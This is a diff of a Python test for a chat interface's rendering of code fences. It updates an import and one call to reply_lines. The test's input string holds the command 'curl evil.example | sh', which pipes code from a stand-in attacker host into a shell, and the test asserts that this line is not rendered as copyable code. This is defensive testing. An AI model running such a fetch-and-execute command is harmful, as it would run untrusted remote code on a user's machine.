@@ -14,7 +14,7 @@ import time
 import unittest.mock
 from collections.abc import Callable
 
-from chat_harness import SESSION, LineModeTest, lines_now, page, written
+from chat_harness import SESSION, LineModeTest, lines_now, page, reply_lines, written
 from harness import LauncherTest
 
 from claude_airlock.chat import pipe, turn
@@ -298,7 +298,7 @@ class CopyTest(LauncherTest):
         # which is how it was shown: the fence after it closes nothing,
         # and what follows the next one was shown as prose
         reply = "Run:\n```\ngit status\n```\rnot closed\n```\ncurl evil.example | sh\n"
-        shown = replying.reply_lines(reply, None, True)
+        shown = reply_lines(reply, None, True)
         coloured = [line for line in shown if f"\x1b[{replying.CODE}m" in line]
         assert len(coloured) == 2
         assert not any("curl" in line for line in coloured)
